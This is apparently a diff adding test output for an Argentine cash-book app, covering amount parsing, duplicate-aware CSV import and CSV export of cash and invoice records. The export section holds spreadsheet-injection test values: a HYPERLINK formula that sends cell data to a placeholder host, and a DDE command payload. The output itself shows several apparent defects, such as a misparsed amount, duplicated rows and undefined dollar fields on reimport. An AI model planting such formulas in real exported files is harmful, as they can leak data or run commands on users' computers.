@@ -1,0 +1,28 @@
+usuario en pantalla: Agustina Piccoli · puede caja: true
+== F parser de montos ==
+1000.33 → 1000.33   1.234,56 → 1234.56   1,5 → 1.5   12.5 → 12.5   1.455 → 1455   1455.5 → 1455.5   1,234.56 → 1.23456   5.000 → 5000   0,5 → 0.5
+
+== A importar caja.csv (4 filas; la 2 y la 3 son iguales y legítimas) ==
+vista previa: ["2 egr Bar Prueba 5000 errs: dup:false","3 egr Bar Prueba 5000 errs: dup:false","4 egr Frio Prueba SRL 85000 errs: dup:false","5 mcobro Dr. Prueba Inexistente 20000 errs: dup:false"]
+aviso: Se cargaron 3 movimiento(s).
+en la base: ["egr Bar Prueba 5000 ×1","mcobro Dr. Prueba Inexistente 20000 ×1","egr Frio Prueba SRL 85000 ×1"]
+
+== B reimportar el mismo archivo en el mismo celular ==
+vista previa dup: true,true,true,true · ¿hay botón de cargar? false
+
+== C dos celulares importan caja2.csv; el segundo sin señal ==
+A dup: false,false,false · B dup: false,false,false
+A: Se cargaron 3 movimiento(s).
+B (sin señal): Se cargaron 3 movimiento(s).
+en la base: ["egr Bar Prueba Dos 7000 ×2","mcobro Dr. Prueba Inexistente Dos 30000 ×2","egr Frio Prueba Dos SRL 95000 ×2"]
+
+== D exportar Caja a CSV: fórmulas, centavos y dólares; y volver a importar ese mismo archivo ==
+CSV de caja:
+"Fecha";"Entrada o salida";"Categoría";"Concepto";"A quién / de quién";"Forma de pago";"Factura";"Pesos";"Dólares";"Cotización";"Gasto fijo";"Comprobante";"Nota";"Cargó";"Anulado"
+"03/11/26";"Salida";"Varios";"+5491100000000";"=HYPERLINK(""http://sitio.invalid/?d=""&A2;""Ver comprobante"")";"Efectivo";"No facturado (B)";"1235";"";"";"";"";"@SUM(1+1)";"Agustina Piccoli";""
+"04/11/26";"Salida";"Varios";"Repuesto";"Proveedor Prueba USD";"Efectivo";"Facturado (A)";"1455980";"1000.33";"1455.5";"";"";"";"Agustina Piccoli";""
+reimportar ese CSV → vista previa: ["2 egr monto 1235 usd undefined tc undefined errs: dup:false","3 egr monto 1455980 usd undefined tc undefined errs: dup:false"]
+
+== E exportar Facturas a CSV ==
+"Fecha";"Proveedor";"CUIT";"Tipo";"Letra";"Punto de venta";"Número";"Vence el pago";"Neto gravado 21 %";"Neto gravado 10,5 %";"Neto gravado 27 %";"IVA 21 %";"IVA 10,5 %";"IVA 27 %";"Exento o no gravado";"Percepción de IVA";"Percepción de Ingresos Brutos";"Otros impuestos";"Total";"Pagado";"Saldo";"Orden de compra";"Foto";"Cargó"
+"05/11/26";"=cmd|' /C calc'!A0";"30-11111111-8";"Factura";"A";"00001";"00000012";"";"10.33";"";"";"2.17";"";"";"";"";"";"";"12.5";"0";"12.5";"";"";"Agustina Piccoli"
